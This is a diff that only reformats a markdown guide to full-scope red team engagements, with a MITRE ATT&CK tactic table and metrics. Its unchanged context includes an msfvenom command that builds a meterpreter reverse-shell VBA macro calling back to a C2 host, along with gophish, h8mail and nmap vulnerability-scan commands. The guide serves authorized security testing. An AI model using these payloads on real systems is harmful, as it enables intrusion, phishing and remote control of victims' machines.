@@ -61,7 +61,7 @@ A full-scope red team engagement simulates real-world adversary behavior across 
 Map the engagement to specific MITRE ATT&CK tactics and techniques based on the threat profile:
 
 | Kill Chain Phase | MITRE ATT&CK Tactic | Example Techniques |
-| ---|---|---|
+| --- | --- | --- |
 | Reconnaissance | TA0043 | T1593 Search Open Websites/Domains, T1589 Gather Victim Identity Info |
 | Resource Development | TA0042 | T1583.001 Acquire Infrastructure: Domains, T1587.001 Develop Capabilities: Malware |
 | Initial Access | TA0001 | T1566.001 Spearphishing Attachment, T1078 Valid Accounts |
@@ -106,6 +106,7 @@ h8mail -t target.com -o h8mail_results.csv
 Common initial access vectors for red team engagements:
 
 **Spearphishing (T1566.001):**
+
 ```bash
 # Generate payload with macro
 msfvenom -p windows/x64/meterpreter/reverse_https LHOST=c2.redteam.local LPORT=443 -f vba -o macro.vba
@@ -116,6 +117,7 @@ gophish --config config.json
 ```
 
 **External Service Exploitation (T1190):**
+
 ```bash
 # Scan for vulnerable services
 nmap -sV -sC --script vuln -p 80,443,8080,8443 target.com -oA vuln_scan
@@ -179,7 +181,7 @@ The report should include:
 ## Metrics and KPIs
 
 | Metric | Description |
-| ---|---|
+| --- | --- |
 | Mean Time to Detect (MTTD) | Average time from action to SOC detection |
 | Mean Time to Respond (MTTR) | Average time from detection to containment |
 | TTP Coverage | Percentage of executed techniques detected |
